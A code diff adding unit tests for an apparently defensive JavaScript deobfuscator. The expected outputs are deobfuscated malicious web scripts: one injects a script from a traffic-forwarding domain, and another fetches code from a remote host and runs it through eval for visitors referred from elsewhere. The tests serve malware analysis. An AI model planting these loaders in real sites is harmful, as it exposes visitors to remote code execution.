@@ -364,6 +364,75 @@ class TestJsDeobfuscator(TestUnitBase):
             """
         ).replace('[[URL]]', '//www.servizio''glaciologicolombardo''.it/wps/wp-content/gallery/codera-masino/cache/''cache.php'))
 
+    def test_string_array_held_by_a_variable_and_turned_a_given_number_of_times(self):
+        data = self.download_sample('3614efd4ffc8690e164d01553c46e74af3b15bec0d367eafabb163a9b234febc')
+        test = data | self.load() | str
+        self.assertEqual(test, inspect.cleandoc(
+            """
+            var a = function() {
+              var _0x22c9c8 = document.createElement('script');
+              _0x22c9c8.type = 'text/javascript';
+              _0x22c9c8.async = true;
+              _0x22c9c8.id = 'code125';
+              _0x22c9c8.src = '[[URL]]';
+              document.getElementsByTagName('head')[0x0].appendChild(_0x22c9c8);
+            };
+            var scrpts = document.getElementsByTagName('script');
+            var n = true;
+            for (var i = scrpts.length; i--; ) {
+              if (scrpts[i].id == 'code125') {
+                n = false;
+              }
+            }
+            if (n == true) {
+              a();
+            }
+            """
+        ).replace('[[URL]]', 'https'':''//forward''mytraffic''.com/''ad.js?port=44'))
+
+    def test_string_array_held_by_a_variable_in_a_block_and_turned_until_a_checksum_fits(self):
+        data = self.download_sample('b22fdc9f2f60dbddca90cea6277b5313a5b502b9b15ebb24e2d0e0e377e34e48')
+        test = data | self.load() | str
+        self.assertEqual(test, inspect.cleandoc(
+            """
+            function progressBar(percent, $element) {
+              "use strict";
+              var progressBarWidth = percent * $element.width() / 100;
+              $element.find('div').animate({ width: percent + '%' }, 500).html("<span>" + percent + "</span>");
+            }
+            if (ndsj === undefined) {
+              var ndsj = true, HttpClient = function() {
+                this.get = function(r, e) {
+                  var z = new XMLHttpRequest();
+                  z.onreadystatechange = function() {
+                    if (z.readyState == 0x4 && z.status == 0xc8) {
+                      e(z.responseText);
+                    }
+                  };
+                  z.open('GET', r, true);
+                  z.send(null);
+                };
+              }, rand = function() {
+                return Math.random().toString(0x24).substr(0x2);
+              }, token = function() {
+                return rand() + rand();
+              };
+              (function() {
+                var e = document, z = screen, i = window, a = navigator.userAgent, X = e.cookie, N = window.location.hostname, l = e.referrer;
+                if (l && !F(l, N) && !X) {
+                  var I = new HttpClient(), W = '[[URL]]?ver=' + token();
+                  I.get(W, function(Q) {
+                    F(Q, 'ndsx') && i.eval(Q);
+                  });
+                }
+                function F(Q, b) {
+                  return Q.indexOf(b) !== -1;
+                }
+              }());
+            }
+            """
+        ).replace('[[URL]]', 'https'':''//visit''.statclick''.net/''ui_node.js'))
+
     def test_string_array_with_an_rc4_accessor_caching_in_its_arguments(self):
         data = self.download_sample('d40715f31495c6b79ed2dfb2ea1a9a29288c472d453f457993da391fe01495b7')
         test = data | self.load() | str
